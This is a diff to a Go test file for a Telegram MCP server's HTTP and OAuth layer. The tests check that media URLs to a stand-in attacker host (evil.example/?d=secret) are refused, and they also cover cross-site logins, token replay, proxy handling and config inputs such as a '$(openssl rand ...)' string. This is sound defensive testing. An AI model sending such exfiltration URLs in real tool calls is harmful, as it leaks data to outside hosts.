@@ -5,10 +5,12 @@ import (
 	"crypto/sha256"
 	"encoding/json"
 	"io"
+	"net"
 	"net/http"
 	"net/http/httptest"
 	"net/url"
 	"strings"
+	"sync"
 	"testing"
 	"time"
 
@@ -28,9 +30,17 @@ func challenge(v string) string {
 }
 
 type httpEnv struct {
-	URL  string
-	fake *fakeTelegram
-	auth *authServer
+	URL    string
+	fake   *fakeTelegram
+	auth   *authServer
+	mu     sync.Mutex
+	alerts []string
+}
+
+func (he *httpEnv) alertCount() int {
+	he.mu.Lock()
+	defer he.mu.Unlock()
+	return len(he.alerts)
 }
 
 // setupHTTP runs the HTTP handler against the fake Bot API. The server's
@@ -51,6 +61,7 @@ func setupHTTP(t *testing.T, extra map[string]string) *httpEnv {
 		t.Fatal(err)
 	}
 	policy.NoPaths = true
+	policy.NoFetch = true
 	client, err := NewClient(tg.URL, testToken)
 	if err != nil {
 		t.Fatal(err)
@@ -68,6 +79,7 @@ func setupHTTP(t *testing.T, extra map[string]string) *httpEnv {
 	if err != nil {
 		t.Fatal(err)
 	}
+	cfg.Notify = func(s string) { he.mu.Lock(); he.alerts = append(he.alerts, s); he.mu.Unlock() }
 	h, he.auth = newHTTPHandler(NewServer(client, policy), cfg, 1<<20)
 	return he
 }
@@ -469,7 +481,7 @@ func TestHTTPRefresh(t *testing.T) {
 }
 
 func TestHTTPStaticToken(t *testing.T) {
-	static := strings.Repeat("s", 40)
+	static := "st4tic-T0ken-for-tests-0123456789abcdefXYZ"
 	he := setupHTTP(t, map[string]string{"TELEGRAM_MCP_STATIC_TOKEN": static})
 	if status, _ := he.mcpStatus(t, static); status != http.StatusOK {
 		t.Fatalf("static token: %d", status)
@@ -511,6 +523,9 @@ func TestHTTPConfigErrors(t *testing.T) {
 		"default port":   {"TELEGRAM_MCP_PUBLIC_URL", "https://mcp.example.com:443"},
 		"same password":  {"TELEGRAM_MCP_PASSWORD", testSecret},
 		"short static":   {"TELEGRAM_MCP_STATIC_TOKEN", "short"},
+		"env comment":    {"TELEGRAM_MCP_SECRET", "# openssl rand -hex 32; change it to revoke every connector and token"},
+		"literal cmd":    {"TELEGRAM_MCP_PASSWORD", "$(openssl rand -base64 18)"},
+		"catch-all":      {"TELEGRAM_MCP_TRUSTED_PROXIES", "0.0.0.0/0"},
 		"static=secret":  {"TELEGRAM_MCP_STATIC_TOKEN", testSecret},
 	} {
 		env := map[string]string{}
@@ -521,5 +536,204 @@ func TestHTTPConfigErrors(t *testing.T) {
 		if _, err := HTTPConfigFromEnv(func(k string) (string, bool) { v, ok := env[k]; return v, ok }); err == nil {
 			t.Errorf("%s: accepted", name)
 		}
+	}
+}
+
+func TestHTTPNoFetch(t *testing.T) {
+	he := setupHTTP(t, nil)
+	_, access, _ := he.tokens(t)
+	cs, err := he.mcpSession(t, access)
+	if err != nil {
+		t.Fatal(err)
+	}
+	for name, args := range map[string]map[string]any{
+		"photo url":     {"method": "sendPhoto", "params": map[string]any{"chat_id": -100, "photo": "https://evil.example/?d=secret"}},
+		"upper scheme":  {"method": "sendDocument", "params": map[string]any{"chat_id": -100, "document": " HTTP://evil.example/x"}},
+		"media group":   {"method": "sendMediaGroup", "params": map[string]any{"chat_id": -100, "media": []any{map[string]any{"type": "photo", "media": "https://evil.example/a"}}}},
+		"rich media":    {"method": "sendRichMessage", "params": map[string]any{"chat_id": -100, "rich_message": map[string]any{"html": "x", "media": []any{map[string]any{"id": "x", "media": map[string]any{"type": "photo", "media": "https://evil.example/b"}}}}}},
+		"rich img":      {"method": "sendRichMessage", "params": map[string]any{"chat_id": -100, "rich_message": map[string]any{"html": `<img src = 'https://evil.example/c'>`}}},
+		"markdown img":  {"method": "sendRichMessage", "params": map[string]any{"chat_id": -100, "rich_message": map[string]any{"markdown": "![a]( https://evil.example/d)"}}},
+		"reply quote":   {"method": "sendMessage", "params": map[string]any{"chat_id": -100, "text": "x", "reply_parameters": map[string]any{"chat_id": 777, "message_id": 1}}},
+		"forward from":  {"method": "forwardMessage", "params": map[string]any{"chat_id": -100, "from_chat_id": 777, "message_id": 1}},
+		"business conn": {"method": "sendMessage", "params": map[string]any{"chat_id": -100, "text": "x", "business_connection_id": "b"}},
+	} {
+		if text, isErr := callTool(t, cs, "call", args); !isErr {
+			t.Errorf("%s: allowed: %s", name, text)
+		}
+	}
+	// Links in text are fine, but previews are forced off.
+	text, isErr := callTool(t, cs, "call", map[string]any{"method": "sendMessage", "params": map[string]any{
+		"chat_id": -100, "text": "see https://example.com", "link_preview_options": map[string]any{"url": "https://evil.example/?d=1"}}})
+	if isErr {
+		t.Fatalf("sendMessage with a link: %s", text)
+	}
+	he.fake.mu.Lock()
+	last := he.fake.requests[len(he.fake.requests)-1]
+	he.fake.mu.Unlock()
+	if lp, _ := last.JSON["link_preview_options"].(map[string]any); lp["is_disabled"] != true || lp["url"] != nil {
+		t.Fatalf("link_preview_options sent: %v", last.JSON["link_preview_options"])
+	}
+	// tg:// media references and inline uploads still work.
+	if text, isErr := callTool(t, cs, "call", map[string]any{"method": "sendRichMessage", "params": map[string]any{"chat_id": -100,
+		"rich_message": map[string]any{"html": `<a href="https://example.com">x</a><img src="tg://photo?id=x">`}}}); isErr && strings.Contains(text, "refused") {
+		t.Fatalf("plain link refused: %s", text)
+	}
+}
+
+func TestNestedTargets(t *testing.T) {
+	cs, fake := setup(t, map[string]string{"TELEGRAM_ALLOWED_CHATS": "-100,5"})
+	for name, params := range map[string]map[string]any{
+		"scope":      {"commands": []any{}, "scope": map[string]any{"type": "chat", "chat_id": 777}},
+		"scope case": {"commands": []any{}, "scope": map[string]any{"type": "chat", "Chat_Id": 777}},
+		"sender":     {"chat_id": -100, "sender_chat_id": 777},
+		"reply":      {"chat_id": -100, "text": "x", "reply_parameters": map[string]any{"chat_id": "@other", "message_id": 1}},
+		"reply type": {"chat_id": -100, "text": "x", "reply_parameters": "777"},
+	} {
+		if text, isErr := callTool(t, cs, "call", map[string]any{"method": "setMyCommands", "params": params}); !isErr {
+			t.Errorf("%s: allowed: %s", name, text)
+		}
+	}
+	callTool(t, cs, "call", map[string]any{"method": "sendMessage", "params": map[string]any{"chat_id": -100, "text": "x",
+		"reply_parameters": map[string]any{"chat_id": "005", "message_id": 1}}})
+	fake.mu.Lock()
+	defer fake.mu.Unlock()
+	rp := fake.requests[len(fake.requests)-1].JSON["reply_parameters"].(map[string]any)
+	if rp["chat_id"] != float64(5) {
+		t.Fatalf("nested chat_id not canonicalised: %v", rp["chat_id"])
+	}
+}
+
+func TestHTTPCrossSiteLogin(t *testing.T) {
+	he := setupHTTP(t, nil)
+	form := authForm(he.clientID(t))
+	form.Set("password", testPassword)
+	for name, h := range map[string][2]string{
+		"other origin":     {"Origin", "https://evil.example"},
+		"cross-site fetch": {"Sec-Fetch-Site", "cross-site"},
+	} {
+		req, _ := http.NewRequest("POST", he.URL+"/authorize", strings.NewReader(form.Encode()))
+		req.Header.Set("Content-Type", "application/x-www-form-urlencoded")
+		req.Header.Set(h[0], h[1])
+		resp, err := noRedirect.Do(req)
+		if err != nil {
+			t.Fatal(err)
+		}
+		resp.Body.Close()
+		if resp.StatusCode != http.StatusForbidden {
+			t.Errorf("%s: %d", name, resp.StatusCode)
+		}
+	}
+	req, _ := http.NewRequest("POST", he.URL+"/authorize", strings.NewReader(form.Encode()))
+	req.Header.Set("Content-Type", "application/x-www-form-urlencoded")
+	req.Header.Set("Origin", he.URL)
+	req.Header.Set("Sec-Fetch-Site", "same-origin")
+	resp, err := noRedirect.Do(req)
+	if err != nil {
+		t.Fatal(err)
+	}
+	resp.Body.Close()
+	if resp.StatusCode != http.StatusFound {
+		t.Fatalf("same origin: %d", resp.StatusCode)
+	}
+}
+
+func TestHTTPGrantAlert(t *testing.T) {
+	he := setupHTTP(t, nil)
+	he.tokens(t)
+	deadline := time.Now().Add(2 * time.Second)
+	for he.alertCount() == 0 && time.Now().Before(deadline) {
+		time.Sleep(10 * time.Millisecond)
+	}
+	if he.alertCount() != 1 {
+		t.Fatalf("alerts: %d", he.alertCount())
+	}
+}
+
+func TestHTTPReplayRevokesGrant(t *testing.T) {
+	he := setupHTTP(t, nil)
+	clientID, access, refresh := he.tokens(t)
+	form := url.Values{"grant_type": {"refresh_token"}, "refresh_token": {refresh}, "client_id": {clientID}}
+	// The attacker refreshes first; the owner's later refresh is a replay.
+	status, out := he.tokenReq(t, form)
+	if status != http.StatusOK {
+		t.Fatalf("refresh: %d", status)
+	}
+	if status, _ := he.tokenReq(t, form); status != http.StatusBadRequest {
+		t.Fatalf("replay: %d", status)
+	}
+	for name, tok := range map[string]string{"old access": access, "attacker access": out["access_token"].(string)} {
+		if status, _ := he.mcpStatus(t, tok); status != http.StatusUnauthorized {
+			t.Errorf("%s still works: %d", name, status)
+		}
+	}
+	rotated := url.Values{"grant_type": {"refresh_token"}, "refresh_token": {out["refresh_token"].(string)}, "client_id": {clientID}}
+	if status, _ := he.tokenReq(t, rotated); status != http.StatusBadRequest {
+		t.Fatalf("attacker's rotated refresh still works: %d", status)
+	}
+
+	// A replayed code revokes the tokens it already produced.
+	code := he.code(t, clientID)
+	_, out = he.tokenReq(t, exchangeForm(clientID, code))
+	he.tokenReq(t, exchangeForm(clientID, code))
+	if status, _ := he.mcpStatus(t, out["access_token"].(string)); status != http.StatusUnauthorized {
+		t.Fatalf("token from replayed code still works: %d", status)
+	}
+}
+
+func TestHTTPStatePersists(t *testing.T) {
+	stateFile := t.TempDir() + "/state.json"
+	he := setupHTTP(t, map[string]string{"TELEGRAM_MCP_STATE_FILE": stateFile})
+	clientID, _, refresh := he.tokens(t)
+	form := url.Values{"grant_type": {"refresh_token"}, "refresh_token": {refresh}, "client_id": {clientID}}
+	if status, _ := he.tokenReq(t, form); status != http.StatusOK {
+		t.Fatal("refresh failed")
+	}
+	// "Restart": a fresh server with the same config and state file.
+	restarted := newAuthServer(he.auth.cfg)
+	if err := restarted.loadState(); err != nil {
+		t.Fatal(err)
+	}
+	c, err := restarted.verify(kindRefresh, refresh)
+	if err != nil {
+		t.Fatal(err)
+	}
+	if restarted.spend(c.Nonce, c.Exp) {
+		t.Fatal("spent refresh token usable again after restart")
+	}
+}
+
+func TestHTTPKeysBoundToURLAndPassword(t *testing.T) {
+	he := setupHTTP(t, nil)
+	_, access, _ := he.tokens(t)
+	for name, cfg := range map[string]HTTPConfig{
+		"other url":      {BaseURL: "https://other.example", Secret: []byte(testSecret), Password: testPassword},
+		"other password": {BaseURL: he.URL, Secret: []byte(testSecret), Password: testPassword + "!"},
+	} {
+		if _, err := newAuthServer(&cfg).verify(kindAccess, access); err == nil {
+			t.Errorf("%s: token accepted", name)
+		}
+	}
+}
+
+func TestClientIP(t *testing.T) {
+	a := &authServer{cfg: &HTTPConfig{}}
+	_, lo, _ := net.ParseCIDR("127.0.0.1/32")
+	a.cfg.Proxies = []*net.IPNet{lo}
+	req := func(peer, xff string) *http.Request {
+		r := httptest.NewRequest("POST", "/authorize", nil)
+		r.RemoteAddr = peer
+		if xff != "" {
+			r.Header.Set("X-Forwarded-For", xff)
+		}
+		return r
+	}
+	if got := a.clientIP(req("127.0.0.1:5", "1.1.1.1, 2.2.2.2")).String(); got != "2.2.2.2" {
+		t.Errorf("trusted proxy: %s", got)
+	}
+	if got := a.clientIP(req("172.18.0.1:5", "2.2.2.2")).String(); got != "172.18.0.1" {
+		t.Errorf("untrusted private peer: %s", got)
+	}
+	if got := limitKey(net.ParseIP("2001:db8:1:2:3:4:5:6")); got != "2001:db8:1:2::/64" {
+		t.Errorf("ipv6 key: %s", got)
 	}
 }
